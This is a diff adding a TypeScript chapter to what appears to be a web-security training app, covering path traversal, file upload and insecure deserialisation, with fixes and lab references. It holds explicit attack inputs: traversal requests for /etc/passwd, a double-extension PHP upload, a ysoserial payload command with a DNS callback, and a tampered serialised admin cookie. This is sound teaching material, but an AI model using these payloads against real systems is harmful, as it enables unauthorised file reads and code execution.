@@ -1,0 +1,72 @@
+import type { Chapter } from './types';
+
+export const W8: Chapter = {
+  id: 'W8',
+  emoji: '📁',
+  title: 'Files & deserialisation',
+  summary: 'File paths, uploads and serialised objects: ways to read server files or run code.',
+  keys: [
+    { emoji: '🧭', title: 'Path traversal', text: '../ escapes the intended folder.' },
+    { emoji: '📤', title: 'Upload', text: 'A webshell upload is instant RCE.' },
+    { emoji: '📦', title: 'Deserialisation', text: 'Untrusted objects run gadget chains.' },
+  ],
+  quiz: [
+    { q: 'Common traversal bypasses?', a: '....//, URL-encoding (%2e%2e%2f), double encoding, absolute paths, null byte on old systems.' },
+    { q: 'Why check uploads by content, not extension?', a: 'Extensions and Content-Type are attacker-controlled; magic bytes and re-encoding are safer.' },
+    { q: 'Tool for Java deserialisation payloads?', a: 'ysoserial.' },
+  ],
+  items: [
+    {
+      id: 'W8.1',
+      title: 'Path traversal',
+      plain: 'A filename parameter accepts ../ and reads files outside its folder.',
+      why: 'Read config, keys and source code.',
+      steps: ['Find params like file=, path=, template=', 'Try ../../../../etc/passwd', 'Try encoded and nested bypasses', 'On Windows: ..\\..\\windows\\win.ini'],
+      http: {
+        req: 'GET /download?file=....//....//....//etc/passwd HTTP/1.1\nHost: shop.example',
+        vuln: 'HTTP/1.1 200 OK\n\nroot:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33…',
+        secure: 'HTTP/1.1 400 Bad Request\n\n{"error":"invalid file"}',
+        grep: 'root:x:0:0',
+      },
+      pass: 'Only names from an allow-list / inside the base dir.',
+      fail: 'Files outside the folder are returned.',
+      fix: 'Map IDs to files; canonicalise and check base dir.',
+      practice: ['PortSwigger lab: File path traversal, simple case', 'PortSwigger lab: traversal sequences stripped non-recursively', 'DVWA → File Inclusion'],
+    },
+    {
+      id: 'W8.2',
+      title: 'Unrestricted file upload',
+      plain: 'Upload a script file and make the server run it.',
+      why: 'Webshell = remote code execution.',
+      steps: ['Upload a harmless test.php with <?php echo 7*7; ?>', 'Try bypasses: .phtml, .php5, double extension, Content-Type change', 'Find where files are stored and open it', 'Also test SVG (XSS) and huge files'],
+      http: {
+        req: 'POST /api/avatar HTTP/1.1\nHost: shop.example\nContent-Type: multipart/form-data; boundary=X\n\n--X\nContent-Disposition: form-data; name="file"; filename="a.php.jpg"\nContent-Type: image/jpeg\n\n<?php echo 7*7; ?>\n--X--',
+        vuln: 'HTTP/1.1 200 OK\n\n{"url":"/uploads/a.php.jpg"}\n\n# GET /uploads/a.php.jpg → 49',
+        secure: 'HTTP/1.1 415 Unsupported Media Type\n\n{"error":"not a valid image"}',
+        grep: '→ 49',
+      },
+      pass: 'Only real images accepted, renamed, stored outside web root, served without execution.',
+      fail: 'Server executes uploaded code.',
+      fix: 'Allow-list types, check magic bytes, re-encode, random names, no exec in upload dir.',
+      practice: ['PortSwigger lab: RCE via web shell upload', 'DVWA → File Upload (low/medium)', 'Juice Shop: upload size/type challenges'],
+    },
+    {
+      id: 'W8.3',
+      title: 'Insecure deserialisation',
+      plain: 'The app turns a cookie or parameter back into an object — attackers craft a malicious one.',
+      why: 'Often remote code execution, or role changes in the object.',
+      steps: ['Spot serialised data: rO0AB (Java), O:4: (PHP), gAS (pickle), base64 blobs', 'Decode and change simple fields (isAdmin)', 'For RCE use ysoserial/phpggc in a lab', 'Use a DNS callback payload for proof'],
+      cmds: [{ label: 'Java payload (lab)', cmd: 'java -jar ysoserial.jar URLDNS http://x.oastify.com | base64 -w0 | head -c 60', out: 'rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZh' }],
+      http: {
+        req: 'GET /account HTTP/1.1\nHost: shop.example\nCookie: session=Tzo0OiJVc2VyIjoyOntzOjQ6Im5hbWUiO3M6NDoiamFuZSI7czo1OiJhZG1pbiI7YjoxO30=',
+        vuln: 'HTTP/1.1 200 OK\n\n<a href="/admin">Admin panel</a>',
+        secure: 'HTTP/1.1 400 Bad Request\n\n{"error":"invalid session signature"}',
+        grep: 'Admin panel',
+      },
+      pass: 'No native deserialisation of client data; sessions signed.',
+      fail: 'Tampered objects are accepted.',
+      fix: 'Use JSON with schema; sign/HMAC data; avoid native serializers.',
+      practice: ['PortSwigger lab: Modifying serialized objects', 'PortSwigger lab: Exploiting Java deserialization with Apache Commons', 'Decode a PHP serialized cookie in Burp Decoder'],
+    },
+  ],
+};
